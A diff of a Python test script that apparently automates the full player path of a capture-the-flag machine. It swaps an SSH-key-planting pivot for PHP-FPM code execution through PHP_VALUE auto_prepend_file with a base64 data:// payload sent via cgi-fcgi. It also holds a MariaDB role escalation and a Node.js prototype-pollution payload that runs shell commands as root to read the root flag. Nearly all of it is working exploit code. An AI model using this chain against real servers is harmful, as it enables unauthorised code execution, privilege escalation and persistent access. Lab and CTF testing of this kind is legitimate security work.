@@ -274,142 +274,101 @@ def ssh_args(key_path: str) -> list[str]:
     ]
 
 
-def get_victor_ssh(key_path: str, session_id: str) -> None:
-    subprocess.run(
-        ["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-f", key_path],
-        check=True, timeout=15
-    )
-    public_key = open(key_path + ".pub", encoding="utf-8").read().strip()
-    php_code = (
-        "<?php file_put_contents('/home/victor/.ssh/authorized_keys', '"
-        + public_key
-        + "' . chr(10)); chmod('/home/victor/.ssh/authorized_keys', 0600); ?>"
-    )
-    encoded_php = base64.b64encode(php_code.encode()).decode()
+def run_victor_php(session_id: str, php_code: str) -> str:
+    payload_b64 = base64.b64encode(php_code.encode()).decode()
     remote_command = (
-        "printf '%s' " + shlex.quote(encoded_php)
-        + " | base64 -d > /tmp/pollution-fcgi.php; "
-        + "CONTENT_LENGTH=$(wc -c < /tmp/pollution-fcgi.php); "
-        + "env -i "
+        "PAYLOAD_B64=" + shlex.quote(payload_b64) + "; "
+        + "PHP_VALUE=\"allow_url_include=1\"$'\\n'\"allow_url_fopen=1\"$'\\n'"
+        + "\"auto_prepend_file='data://text/plain\\;base64,$PAYLOAD_B64'\"; "
+        + "env -i PHP_VALUE=\"$PHP_VALUE\" "
         + "SCRIPT_FILENAME=/var/www/developers/public/index.php "
-        + "REQUEST_METHOD=POST "
-        + "REQUEST_URI=/index.php?page=home "
-        + "QUERY_STRING=page=home "
-        + "DOCUMENT_ROOT=/var/www/developers/public "
-        + "SERVER_PROTOCOL=HTTP/1.1 "
-        + "GATEWAY_INTERFACE=CGI/1.1 "
-        + "SERVER_SOFTWARE=Apache "
-        + "REMOTE_ADDR=127.0.0.1 "
-        + "REMOTE_PORT=12345 "
-        + "SERVER_ADDR=127.0.0.1 "
-        + "SERVER_PORT=80 "
-        + "SERVER_NAME=developers.collect.htb "
-        + "CONTENT_TYPE=application/x-www-form-urlencoded "
-        + "CONTENT_LENGTH=$CONTENT_LENGTH "
-        + "PHP_VALUE=auto_prepend_file=php://input "
-        + "/usr/bin/cgi-fcgi -bind -connect 127.0.0.1:9000 "
-        + "< /tmp/pollution-fcgi.php"
+        + "SCRIPT_NAME=/var/www/developers/public/index.php "
+        + "REQUEST_URI='/index.php?page=home' "
+        + "QUERY_STRING='page=home' "
+        + "HTTP_HOST=developers.collect.htb "
+        + "REQUEST_METHOD=GET "
+        + "/usr/bin/cgi-fcgi -bind -connect 127.0.0.1:9000"
     )
     output = run_www_command(session_id, remote_command)
     check("Content-type:" in output or "Status:" in output,
           "www-data can submit a real FastCGI request to the victor pool")
+    return output
 
-    result = subprocess.run(
-        ssh_args(key_path) + ["victor@pollution-target", "id"],
-        text=True, capture_output=True, timeout=15
+
+def verify_victor_fastcgi(session_id: str) -> None:
+    php_code = (
+        "<?php "
+        "echo '\\nTTP_FASTCGI_UID=' . posix_geteuid() . '\\n'; "
+        "echo 'TTP_USER_FLAG=' . trim(file_get_contents('/home/victor/user.txt')) . '\\n'; "
+        "?>"
     )
-    check(result.returncode == 0 and "uid=1002(victor)" in result.stdout,
-          "FastCGI pivot provides a real victor SSH session")
-    user_flag = subprocess.run(
-        ssh_args(key_path) + ["victor@pollution-target", "cat /home/victor/user.txt"],
-        text=True, capture_output=True, timeout=15, check=True
-    ).stdout.strip()
-    check(user_flag == EXPECTED_USER, "Victor reads the fixed User Flag")
+    output = run_victor_php(session_id, php_code)
+    check("TTP_FASTCGI_UID=1002" in output,
+          "FastCGI executes PHP code in the victor UID context")
+    check("TTP_USER_FLAG=" + EXPECTED_USER in output,
+          "Victor FastCGI context reads the fixed User Flag")
 
 
-def exploit_node_prototype_pollution(key_path: str, api_user: str, api_password: str, db_password: str) -> None:
-    sql = "UPDATE users SET role='admin' WHERE username='" + api_user + "'"
-    remote = (
-        "MYSQL_PWD=" + shlex.quote(db_password)
-        + " mariadb --protocol=tcp -h127.0.0.1 -uwebapp_user pollution_api -e "
-        + shlex.quote(sql)
-    )
-    update = subprocess.run(
-        ssh_args(key_path) + ["victor@pollution-target", remote],
-        text=True, capture_output=True, timeout=20
-    )
-    check(update.returncode == 0, "Victor can update the internal API role in MariaDB")
-
-    tunnel = subprocess.Popen(
-        ssh_args(key_path) + [
-            "-N", "-L", "127.0.0.1:13000:127.0.0.1:3000", "victor@pollution-target"
-        ],
-        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
-    )
-    try:
-        api = "http://127.0.0.1:13000"
-        for _ in range(30):
-            try:
-                health = requests.get(api + "/health", timeout=2)
-                if health.status_code == 200:
-                    break
-            except requests.RequestException:
-                time.sleep(0.5)
-        else:
-            raise AssertionError("SSH tunnel did not reach the loopback-only Node API")
-
-        login = requests.post(api + "/auth/login", json={
-            "username": api_user,
-            "password": api_password
-        }, timeout=10)
-        jwt_token = login.json().get("Header", {}).get("x-access-token", "")
-        check(login.status_code == 200 and jwt_token.count(".") == 2,
-              "Promoted API account receives an administrator JWT")
-
-        js = (
-            "console.log(require('child_process').execSync("
-            "'id > /tmp/pollution-root-proof; "
-            "cat /root/root.txt >> /tmp/pollution-root-proof'"
-            ").toString())//"
+def exploit_node_prototype_pollution(session_id: str, api_user: str, api_password: str, db_password: str) -> None:
+    php_config = {
+        "api_user": api_user,
+        "api_password": api_password,
+        "db_password": db_password,
+        "root_proof_command": (
+            "id > /tmp/pollution-root-proof; "
+            "cat /root/root.txt >> /tmp/pollution-root-proof"
         )
-        payload = {
-            "text": "CI verification message",
-            "__proto__": {
-                "shell": "/proc/self/exe",
-                "argv0": js,
-                "NODE_OPTIONS": "--require /proc/self/cmdline"
-            }
-        }
-        response = requests.post(
-            api + "/admin/messages/send",
-            headers={"x-access-token": jwt_token},
-            json=payload,
-            timeout=15
-        )
-        check(response.status_code == 200 and response.json().get("Status") == "Ok",
-              "Real admin message route processes the merged JSON object")
+    }
+    encoded_config = base64.b64encode(json.dumps(php_config).encode()).decode()
+    php_code = (
+        "<?php "
+        "$cfg=json_decode(base64_decode('" + encoded_config + "'),true);"
+        "$db=new mysqli('127.0.0.1','webapp_user',$cfg['db_password'],'pollution_api');"
+        "if($db->connect_errno){echo 'TTP_DB_ERROR';return;}"
+        "$stmt=$db->prepare(\"UPDATE users SET role='admin' WHERE username=?\");"
+        "$stmt->bind_param('s',$cfg['api_user']);$stmt->execute();"
+        "$login=curl_init('http://127.0.0.1:3000/auth/login');"
+        "curl_setopt_array($login,[CURLOPT_RETURNTRANSFER=>true,CURLOPT_POST=>true,"
+        "CURLOPT_HTTPHEADER=>['Content-Type: application/json'],"
+        "CURLOPT_POSTFIELDS=>json_encode(['username'=>$cfg['api_user'],'password'=>$cfg['api_password']])]);"
+        "$login_body=curl_exec($login);$login_status=curl_getinfo($login,CURLINFO_RESPONSE_CODE);curl_close($login);"
+        "$login_json=json_decode($login_body,true);"
+        "$jwt=$login_json['Header']['x-access-token']??'';"
+        "if(!$jwt){echo 'TTP_LOGIN_ERROR=' . $login_status . ':' . base64_encode((string)$login_body);return;}"
+        "$js=\"console.log(require('child_process').execSync('\".$cfg['root_proof_command'].\"').toString())//\";"
+        "$payload=['text'=>'CI verification message','__proto__'=>["
+        "'shell'=>'/proc/self/exe','argv0'=>$js,'NODE_OPTIONS'=>'--require /proc/self/cmdline']];"
+        "$request=curl_init('http://127.0.0.1:3000/admin/messages/send');"
+        "curl_setopt_array($request,[CURLOPT_RETURNTRANSFER=>true,CURLOPT_POST=>true,"
+        "CURLOPT_HTTPHEADER=>['Content-Type: application/json','x-access-token: '.$jwt],"
+        "CURLOPT_POSTFIELDS=>json_encode($payload)]);"
+        "$body=curl_exec($request);$status=curl_getinfo($request,CURLINFO_RESPONSE_CODE);curl_close($request);"
+        "echo 'TTP_NODE_STATUS='.$status.'\\n';"
+        "echo 'TTP_NODE_BODY='.base64_encode((string)$body).'\\n';"
+        "?>"
+    )
+    output = run_victor_php(session_id, php_code)
+    check("TTP_NODE_STATUS=200" in output,
+          "Victor-context PHP request reaches the loopback Node API and submits the polluted message")
 
-        proof = ""
-        for _ in range(30):
-            result = subprocess.run(
-                ssh_args(key_path) + [
-                    "victor@pollution-target",
-                    "cat /tmp/pollution-root-proof 2>/dev/null || true"
-                ],
-                text=True, capture_output=True, timeout=10
-            )
-            proof = result.stdout.strip()
-            if EXPECTED_ROOT in proof:
-                break
-            time.sleep(1)
-        check("uid=0(root)" in proof and EXPECTED_ROOT in proof,
-              "Node child-process prototype pollution executes as container root and reads the Root Flag")
-    finally:
-        tunnel.terminate()
-        try:
-            tunnel.wait(timeout=5)
-        except subprocess.TimeoutExpired:
-            tunnel.kill()
+    proof_php = (
+        "<?php "
+        "if(is_file('/tmp/pollution-root-proof')){"
+        "echo 'TTP_ROOT_PROOF=' . base64_encode(file_get_contents('/tmp/pollution-root-proof'));"
+        "} else { echo 'TTP_ROOT_PROOF=PENDING'; } "
+        "?>"
+    )
+    proof = ""
+    for _ in range(30):
+        proof = run_victor_php(session_id, proof_php)
+        if "TTP_ROOT_PROOF=" in proof and "PENDING" not in proof:
+            break
+        time.sleep(1)
+    encoded_proof = re.search(r"TTP_ROOT_PROOF=([A-Za-z0-9+/=]+)", proof)
+    check(encoded_proof is not None, "Node child process created the root proof file")
+    decoded_proof = base64.b64decode(encoded_proof.group(1)).decode("utf-8", "replace")
+    check("uid=0(root)" in decoded_proof and EXPECTED_ROOT in decoded_proof,
+          "Node.js prototype pollution executes as container root and reads the fixed Root Flag")
 
 
 def main() -> None:
@@ -433,10 +392,10 @@ def main() -> None:
 
         print("[4/6] PHP filter chain and FastCGI pivot", flush=True)
         get_www_data_shell(session_id)
-        get_victor_ssh(key_path, session_id)
+        verify_victor_fastcgi(session_id)
 
         print("[5/6] Node.js prototype pollution", flush=True)
-        exploit_node_prototype_pollution(key_path, api_user, api_password, db_password)
+        exploit_node_prototype_pollution(session_id, api_user, api_password, db_password)
 
         print("[6/6] Full-chain acceptance", flush=True)
         print("Pollution complete player-path E2E: PASS", flush=True)
